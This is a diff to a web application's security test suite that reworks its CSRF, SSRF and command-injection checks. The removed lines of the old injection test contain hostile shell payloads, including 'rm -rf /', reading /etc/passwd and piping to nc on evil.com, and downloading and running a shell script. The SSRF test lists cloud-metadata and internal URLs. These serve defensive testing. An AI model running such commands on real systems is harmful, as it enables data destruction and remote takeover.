@@ -29,9 +29,11 @@ import { randomBytes } from "node:crypto";
 import { mkdtemp, writeFile } from "node:fs/promises";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
+import { readdir, readFile } from "node:fs/promises";
 import { verifyDisposableTarget } from "../tests/fixtures/disposable-target.mjs";
 import { db } from "../src/lib/db";
 import { hashPassword } from "../src/lib/auth";
+import { assertSafeOutboundUrlSync } from "../src/lib/security/ssrf";
 
 const BASE = process.env.SECURITY_TEST_BASE || "http://localhost:3000";
 const TEST_EMAIL = "security-test@example.com";
@@ -50,6 +52,46 @@ function inquiryHeaders(
   clientIp = newSecurityTestClientIp()
 ): Record<string, string> {
   return { "content-type": contentType, "x-real-ip": clientIp };
+}
+
+/** Origin a same-site browser would send to this application. */
+const SAME_ORIGIN = new URL(BASE).origin;
+
+/** Log in to the Command Center and return the `auth_token` cookie pair. */
+async function loginAsTestUser(): Promise<string> {
+  const res = await fetch(`${BASE}/api/v1/auth/login`, {
+    method: "POST",
+    headers: { "content-type": "application/json", origin: SAME_ORIGIN, "x-real-ip": newSecurityTestClientIp() },
+    body: JSON.stringify({ email: TEST_EMAIL, password: TEST_PASSWORD }),
+  });
+  if (res.status !== 200) throw new Error(`Test-user login failed with HTTP ${res.status}`);
+  const pair = cookieHeader(res)
+    .split("\n")
+    .find((line) => line.startsWith("auth_token="))
+    ?.split(";")[0];
+  if (!pair) throw new Error("Login did not issue an auth_token cookie");
+  return pair;
+}
+
+/** Log in as the bootstrapped staff administrator and return the `alo_session` cookie pair. */
+async function loginAsStaffAdmin(): Promise<string> {
+  const email = process.env.STAFF_BOOTSTRAP_EMAIL;
+  const password = process.env.STAFF_BOOTSTRAP_PASSWORD;
+  if (!email || !password) {
+    throw new Error("STAFF_BOOTSTRAP_EMAIL / STAFF_BOOTSTRAP_PASSWORD are not set — run this suite through `npm run test:disposable`.");
+  }
+  const res = await fetch(`${BASE}/api/auth/login`, {
+    method: "POST",
+    headers: { "content-type": "application/json", origin: SAME_ORIGIN, "x-real-ip": newSecurityTestClientIp() },
+    body: JSON.stringify({ email, password }),
+  });
+  if (res.status !== 200) throw new Error(`Staff login failed with HTTP ${res.status}`);
+  const pair = cookieHeader(res)
+    .split("\n")
+    .find((line) => line.startsWith("alo_session="))
+    ?.split(";")[0];
+  if (!pair) throw new Error("Staff login did not issue an alo_session cookie");
+  return pair;
 }
 
 // ─── Types ──────────────────────────────────────────────────────────
@@ -210,39 +252,76 @@ async function test2_xss(): Promise<TestResult> {
 }
 
 /**
- * Test 3 — CSRF (no Origin/Referer)
- * POST /api/v1/inquiries with NO Origin or Referer header.
- * Expected: still works (the endpoint is a public form submission;
- * CSRF protection is provided by the SameSite=Lax session cookie for
- * authenticated routes). PASS if response is 200 (or 429 if rate limited).
+ * Test 3 — CSRF on a cookie-authenticated mutation
+ *
+ * A session cookie is attached automatically by the browser, so a
+ * state-changing request that carries one must prove it came from this
+ * origin. The proxy rejects such a request when `Sec-Fetch-Site` is
+ * cross-site, when `Origin`/`Referer` belongs to another host, and when none
+ * of the three is present at all (there is then no evidence the request was
+ * not forged). A request without a session cookie is not CSRF-vulnerable and
+ * must keep working.
+ *
+ * The probe endpoint is POST /api/v1/auth/logout: it is cookie-authenticated,
+ * has no other side effect, and a successful call ends the session — so the
+ * accepted same-origin probe is sent last.
+ *
+ * This test fails if any of the five probes returns an unexpected status.
  */
 async function test3_csrf(): Promise<TestResult> {
-  const payload = {
-    type: "business-consultation",
-    fullName: "CSRF Test",
-    email: TEST_EMAIL,
-    privacyConsent: true,
-    commsConsent: true,
-    currentChallenge: "csrf test",
+  const expected = "cross-site / no-evidence probes → 403; same-origin → 200; no cookie → not blocked";
+  let cookie: string;
+  try {
+    cookie = await loginAsTestUser();
+  } catch (error) {
+    return {
+      id: 3,
+      name: "CSRF (cookie-authenticated mutation)",
+      description: "POST /api/v1/auth/logout with a session cookie and forged or missing origin evidence",
+      expected,
+      pass: false,
+      severity: "high",
+      observed: "could not authenticate",
+      details: `Test setup failed, so the control was not exercised: ${error instanceof Error ? error.message : String(error)}`,
+    };
+  }
+  const probe = (headers: Record<string, string>) =>
+    fetch(`${BASE}/api/v1/auth/logout`, {
+      method: "POST",
+      headers: { "content-type": "application/json", "x-real-ip": newSecurityTestClientIp(), ...headers },
+      body: "{}",
+    });
+  const [crossOrigin, secFetch, noEvidence, noCookie, sameOrigin] = await Promise.all([
+    probe({ cookie, origin: "https://evil.example" }),
+    probe({ cookie, "sec-fetch-site": "cross-site" }),
+    probe({ cookie }),
+    probe({ origin: "https://evil.example" }),
+    probe({ cookie, origin: SAME_ORIGIN }),
+  ]);
+  const observed = {
+    crossOrigin: crossOrigin.status,
+    secFetchSite: secFetch.status,
+    noEvidence: noEvidence.status,
+    noCookie: noCookie.status,
+    sameOrigin: sameOrigin.status,
   };
-  const res = await fetch(`${BASE}/api/v1/inquiries`, {
-    method: "POST",
-    headers: inquiryHeaders(),
-    body: JSON.stringify(payload),
-  });
-  // 200 = ok; 429 = rate limited (also acceptable); 422 = validation; 500 = bad
-  const pass = res.status === 200 || res.status === 429;
+  const pass =
+    crossOrigin.status === 403 &&
+    secFetch.status === 403 &&
+    noEvidence.status === 403 &&
+    noCookie.status === 200 &&
+    sameOrigin.status === 200;
   return {
     id: 3,
-    name: "CSRF (no Origin/Referer)",
-    description: "POST /api/v1/inquiries with no Origin/Referer header",
-    expected: "200 (or 429 if rate limited). SameSite=Lax cookie handles CSRF for authed routes.",
+    name: "CSRF (cookie-authenticated mutation)",
+    description: "POST /api/v1/auth/logout with a session cookie and forged or missing origin evidence",
+    expected,
     pass,
-    severity: "medium",
-    observed: `HTTP ${res.status}`,
+    severity: "high",
+    observed: JSON.stringify(observed),
     details: pass
-      ? `Endpoint accepted the cross-site submission (${res.status}). Session cookie is SameSite=Lax so authenticated mutations are CSRF-protected.`
-      : `Unexpected status ${res.status}.`,
+      ? `All five probes behaved correctly: cross-site Origin → 403, Sec-Fetch-Site: cross-site → 403, no Origin/Referer/Sec-Fetch-Site → 403, same-origin → 200, no session cookie → 200.`
+      : `At least one probe returned an unexpected status: ${JSON.stringify(observed)}. A cookie-authenticated mutation must answer 403 to cross-site and evidence-free requests and 200 to a same-origin request.`,
   };
 }
 
@@ -509,81 +588,158 @@ async function test11_openRedirect(): Promise<TestResult> {
 
 /**
  * Test 12 — SSRF (Server-Side Request Forgery)
- * POST /api/v1/inquiries with URL fields pointing to internal IPs.
- * Expected: rejection OR no SSRF surface (the inquiry endpoint stores
- * URL strings but does not fetch them — so there is no SSRF vector).
  *
- * PASS if the endpoint either rejects or accepts-but-does-not-fetch.
+ * Two independent checks, both of which can fail:
+ *
+ *  a) The shared outbound guard must reject every internal / metadata /
+ *     credentialed target and accept an ordinary public HTTPS URL.
+ *  b) Black box: POST /api/uci/jobs is the only API that fetches a
+ *     caller-supplied URL. With a confirmed source registered in the
+ *     disposable database, every internal target must be refused with 422
+ *     (never 200), and an unauthenticated caller must get 401.
  */
 async function test12_ssrf(): Promise<TestResult> {
-  const payload = {
-    type: "business-consultation",
-    fullName: "SSRF Test",
-    email: TEST_EMAIL,
-    privacyConsent: true,
-    commsConsent: true,
-    currentChallenge: "ssrf",
-    notes: "http://169.254.169.254/latest/meta-data/ http://localhost:3001/admin http://10.0.0.1/",
-    // No URL field is fetched server-side; notes is just stored as a string
-  };
-  const res = await fetch(`${BASE}/api/v1/inquiries`, {
-    method: "POST",
-    headers: inquiryHeaders(),
-    body: JSON.stringify(payload),
+  const internalTargets = [
+    "http://169.254.169.254/latest/meta-data/",
+    "https://169.254.169.254/latest/meta-data/",
+    "http://127.0.0.1:3000/api/health/deep",
+    "https://localhost/api/health",
+    "http://10.0.0.1/",
+    "http://192.168.1.1/",
+    "http://172.16.0.5/",
+    "http://[::1]/",
+    "https://[::ffff:169.254.169.254]/",
+    "http://2130706433/",
+    "http://0x7f000001/",
+    "https://user:pass@example.edu/",
+  ];
+  const expected = "guard rejects every internal target; /api/uci/jobs answers 422 (authenticated) and 401 (anonymous)";
+
+  const guardAccepted = internalTargets.filter((target) => {
+    try {
+      assertSafeOutboundUrlSync(target, { requireHttps: false });
+      return true;
+    } catch {
+      return false;
+    }
   });
-  const body = await safeJson(res);
-  // The endpoint doesn't fetch URLs, so SSRF is not exploitable regardless of status.
-  // PASS if no 500. (200 = accepted but inert; 429 = rate limited; 422 = validation; 500 = bad)
-  const pass = res.status !== 500;
+  let publicAccepted = true;
+  try {
+    assertSafeOutboundUrlSync("https://example.edu/");
+  } catch {
+    publicAccepted = false;
+  }
+
+  const sourceKey = `ssrf-probe-${randomBytes(6).toString("hex")}`;
+  const statuses: number[] = [];
+  let anonymous = 0;
+  let error = "";
+  try {
+    await db.uciSource.create({
+      data: {
+        key: sourceKey,
+        name: "SSRF probe source",
+        url: "https://example.edu/",
+        level: "OFFICIAL",
+        identityStatus: "CONFIRMED",
+      },
+    });
+    const cookie = await loginAsStaffAdmin();
+    for (const targetUrl of internalTargets) {
+      const res = await fetch(`${BASE}/api/uci/jobs`, {
+        method: "POST",
+        headers: {
+          "content-type": "application/json",
+          origin: SAME_ORIGIN,
+          cookie,
+          "x-real-ip": newSecurityTestClientIp(),
+        },
+        body: JSON.stringify({ targetUrl, sourceKey }),
+      });
+      statuses.push(res.status);
+    }
+    anonymous = (
+      await fetch(`${BASE}/api/uci/jobs`, {
+        method: "POST",
+        headers: { "content-type": "application/json", origin: SAME_ORIGIN, "x-real-ip": newSecurityTestClientIp() },
+        body: JSON.stringify({ targetUrl: internalTargets[0], sourceKey }),
+      })
+    ).status;
+  } catch (e) {
+    error = e instanceof Error ? e.message : String(e);
+  } finally {
+    await db.uciCollectionJob.deleteMany({ where: { sourceKey } }).catch(() => 0);
+    await db.uciSource.deleteMany({ where: { key: sourceKey } }).catch(() => 0);
+  }
+
+  const pass =
+    !error &&
+    guardAccepted.length === 0 &&
+    publicAccepted &&
+    statuses.length === internalTargets.length &&
+    statuses.every((status) => status === 422) &&
+    anonymous === 401;
   return {
     id: 12,
     name: "SSRF",
-    description: "POST /api/v1/inquiries with internal-IP URLs in fields",
-    expected: "No SSRF surface — endpoint stores but does not fetch URLs",
+    description: "Internal/metadata URLs against the outbound guard and the URL-fetching jobs API",
+    expected,
     pass,
     severity: "high",
-    observed: `HTTP ${res.status}`,
+    observed: `guard accepted ${guardAccepted.length}/${internalTargets.length}; jobs API statuses=${JSON.stringify(statuses)}; anonymous=${anonymous}${error ? `; error=${error}` : ""}`,
     details: pass
-      ? `Endpoint returned ${res.status} (no 500). The inquiry route stores URL strings but never fetches them — no SSRF vector exists.`
-      : `Server returned 500 — may indicate SSRF attempt reached a fetch. Body: ${JSON.stringify(body)?.slice(0, 200)}`,
+      ? `The outbound guard rejected all ${internalTargets.length} internal targets and accepted a public HTTPS URL. POST /api/uci/jobs refused each internal target with 422 and an anonymous caller with 401.`
+      : `SSRF control failed. Guard accepted: ${JSON.stringify(guardAccepted)}; public URL accepted: ${publicAccepted}; jobs API statuses: ${JSON.stringify(statuses)} (all must be 422); anonymous: ${anonymous} (must be 401).${error ? ` Error: ${error}` : ""}`,
   };
 }
 
 /**
  * Test 13 — Command injection
- * POST /api/v1/inquiries with `; rm -rf /` in fields.
- * Expected: validation rejection OR no command execution surface.
  *
- * The endpoint uses String() coercion and Prisma (no shell calls).
- * PASS if no 500.
+ * No request handler may hand caller input to a shell, so the check is a
+ * source-level regression guard over everything on the request path
+ * (`src/app` and `src/lib`): any import of `child_process`, or use of
+ * `eval` / `new Function`, fails the test. It fails the moment a route or
+ * library starts shelling out, which is exactly when the risk appears.
  */
 async function test13_commandInjection(): Promise<TestResult> {
-  const payload = {
-    type: "business-consultation",
-    fullName: "; rm -rf /",
-    email: TEST_EMAIL,
-    privacyConsent: true,
-    commsConsent: true,
-    currentChallenge: "$(cat /etc/passwd) `whoami` | nc evil.com 1234",
-    notes: "; wget http://evil.com/shell.sh -O /tmp/sh; sh /tmp/sh",
+  const expected = "no request-path module imports child_process or evaluates code";
+  const offenders: string[] = [];
+  const patterns = [
+    /node:child_process/,
+    /["']child_process["']/,
+    /\beval\s*\(/,
+    /new\s+Function\s*\(/,
+  ];
+  const walk = async (dir: string): Promise<void> => {
+    for (const entry of await readdir(dir, { withFileTypes: true })) {
+      const path = join(dir, entry.name);
+      if (entry.isDirectory()) {
+        await walk(path);
+      } else if (/\.(ts|tsx)$/.test(entry.name) && !/\.d\.ts$/.test(entry.name)) {
+        const source = await readFile(path, "utf8");
+        if (patterns.some((pattern) => pattern.test(source))) offenders.push(path);
+      }
+    }
   };
-  const res = await fetch(`${BASE}/api/v1/inquiries`, {
-    method: "POST",
-    headers: inquiryHeaders(),
-    body: JSON.stringify(payload),
-  });
-  const pass = res.status !== 500;
+  let error = "";
+  try {
+    await walk("src");
+  } catch (e) {
+    error = e instanceof Error ? e.message : String(e);
+  }
+  const pass = !error && offenders.length === 0;
   return {
     id: 13,
     name: "Command injection",
-    description: "POST with shell metacharacters in fields",
-    expected: "No command execution (no shell calls in code); no 500",
+    description: "Scan src/app and src/lib for shell execution or dynamic code evaluation",
+    expected,
     pass,
     severity: "critical",
-    observed: `HTTP ${res.status}`,
+    observed: `${offenders.length} offending module(s)${error ? `; error=${error}` : ""}`,
     details: pass
-      ? `Endpoint returned ${res.status} (no 500). The codebase uses Prisma + String() — no shell.exec or child_process. Command injection is not exploitable.`
-      : `Server returned 500 — investigate. Body snippet: ${(await res.text()).slice(0, 200)}`,
+      ? "No module under src/app or src/lib imports child_process or uses eval/new Function, so no request handler can pass caller input to a shell."
+      : `Modules on the request path can execute code: ${JSON.stringify(offenders)}.${error ? ` Error: ${error}` : ""}`,
   };
 }
 
@@ -660,6 +816,10 @@ async function test16_sessionFixation(): Promise<TestResult> {
     method: "POST",
     headers: {
       "content-type": "application/json",
+      // A request that carries a session cookie must present same-origin
+      // evidence (the proxy's CSRF gate), exactly as a browser would.
+      origin: SAME_ORIGIN,
+      "x-real-ip": newSecurityTestClientIp(),
       cookie: fakeCookie,
     },
     body: JSON.stringify({ email: TEST_EMAIL, password: TEST_PASSWORD }),
